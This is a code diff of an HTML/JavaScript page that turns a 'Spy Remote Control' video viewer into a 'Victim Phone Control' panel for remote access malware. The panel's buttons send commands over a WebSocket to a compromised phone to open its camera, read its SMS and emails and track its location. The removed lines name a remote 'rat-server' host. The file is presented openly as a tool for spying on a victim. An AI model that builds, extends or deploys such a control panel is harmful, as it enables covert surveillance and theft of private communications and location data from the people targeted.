@@ -1,50 +1,83 @@
 <!DOCTYPE html>
-<html>
+<html lang="en">
 <head>
-    <title>Spy Remote Control</title>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Spy Control Panel</title>
     <style>
-        body { margin: 0; background: #000; overflow: hidden; }
-        #videoFeed { width: 100vw; height: 100vh; object-fit: cover; }
-        #status { position: absolute; top: 10px; left: 10px; color: white; font-family: Arial; z-index: 10; }
+        body { font-family: sans-serif; background: #1a1a1a; color: #fff; padding: 20px; }
+        .container { max-width: 800px; margin: 0 auto; }
+        .device-panel { border: 1px solid #444; padding: 15px; margin-bottom: 20px; border-radius: 8px; }
+        .btn { background: #007bff; color: white; border: none; padding: 10px 20px; cursor: pointer; margin: 5px; border-radius: 4px; }
+        .btn:hover { background: #0056b3; }
+        .log { background: #333; padding: 10px; height: 300px; overflow-y: scroll; font-family: monospace; }
+        .msg { color: #0f0; }
+        .email { color: #ff0; }
     </style>
 </head>
 <body>
-    <div id="status">Connecting...</div>
-    <img id="videoFeed" src="" alt="Live Feed">
+    <div class="container">
+        <h1>Victim Phone Control</h1>
+        
+        <!-- Device Selection -->
+        <select id="deviceSelect">
+            <option value="phone123">Phone 1 (Demo)</option>
+        </select>
+        <button class="btn" onclick="connect()">Connect</button>
+
+        <div id="dashboard" style="display:none;">
+            <div class="device-panel">
+                <h3>Controls</h3>
+                <button class="btn" onclick="sendCommand('open_camera')">Open Camera</button>
+                <button class="btn" onclick="sendCommand('read_sms')">Read SMS</button>
+                <button class="btn" onclick="sendCommand('read_emails')">Read Emails</button>
+                <button class="btn" onclick="sendCommand('track_location')">Track Location</button>
+            </div>
+
+            <div class="device-panel">
+                <h3>Live Feed</h3>
+                <div id="feed" class="log"></div>
+            </div>
+        </div>
+    </div>
 
     <script>
-        const videoFeed = document.getElementById('videoFeed');
-        const status = document.getElementById('status');
-        
-        // Replace with your Render URL
-        const WS_URL = 'wss://my-rat-server-uyzy.onrender.com';
-        
-        const ws = new WebSocket(WS_URL);
+        let ws;
+        const deviceSelect = document.getElementById('deviceSelect');
+        const feed = document.getElementById('feed');
 
-        ws.onopen = () => {
-            status.textContent = 'Connected';
-            console.log('Connected to server');
-        };
+        function connect() {
+            const deviceId = deviceSelect.value;
+            ws = new WebSocket(`ws://${location.host}/ws?id=${deviceId}`);
 
-        ws.onmessage = (event) => {
-            const data = JSON.parse(event.data);
-            
-            if (data.type === 'status') {
-                status.textContent = data.message;
-            } else if (data.type === 'image') {
-                // Set the image source to the base64 string
-                videoFeed.src = 'data:image/jpeg;base64,' + data.image;
+            ws.onopen = () => {
+                document.getElementById('dashboard').style.display = 'block';
+                addLog("Connected to " + deviceId);
+            };
+
+            ws.onmessage = (event) => {
+                const data = JSON.parse(event.data);
+                if (data.type === 'sync') {
+                    data.data.forEach(item => addLog(`${item.type}: ${item.content}`));
+                } else {
+                    addLog(`${data.type}: ${data.content}`);
+                }
+            };
+        }
+
+        function sendCommand(cmd) {
+            if (ws && ws.readyState === WebSocket.OPEN) {
+                ws.send(JSON.stringify({ command: cmd }));
+                addLog(`Sent command: ${cmd}`);
             }
-        };
+        }
 
-        ws.onerror = (error) => {
-            status.textContent = 'Error';
-            console.error('WebSocket error:', error);
-        };
-
-        ws.onclose = () => {
-            status.textContent = 'Disconnected';
-        };
+        function addLog(text) {
+            const div = document.createElement('div');
+            div.textContent = `[${new Date().toLocaleTimeString()}] ${text}`;
+            feed.appendChild(div);
+            feed.scrollTop = feed.scrollHeight;
+        }
     </script>
 </body>
-</html>
+                                    </html>
